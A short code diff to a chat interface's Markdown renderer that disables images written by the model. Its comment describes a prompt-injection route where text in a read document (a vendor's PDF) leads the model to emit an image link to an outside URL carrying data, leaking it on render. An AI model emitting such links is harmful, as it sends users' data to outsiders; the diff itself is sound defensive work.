@@ -41,6 +41,9 @@ const md: Components = {
   tr: styled("tr", "border-t first:border-t-0"),
   th: styled("th", "px-2.5 py-1.5 font-medium"),
   td: styled("td", "px-2.5 py-1.5 tabular-nums"),
+  // Never load an image the model wrote: text it read (a vendor's PDF) could make it write ![](https://outside/?data=…),
+  // and the browser would send that on render, no click needed. Photos come as attachments, not Markdown.
+  img: () => null,
 };
 
 const stepLabel = (name: string) => STEP_LABELS[name] ?? (name.startsWith("propose_") ? "Prepared an approval" : name.replaceAll("_", " "));
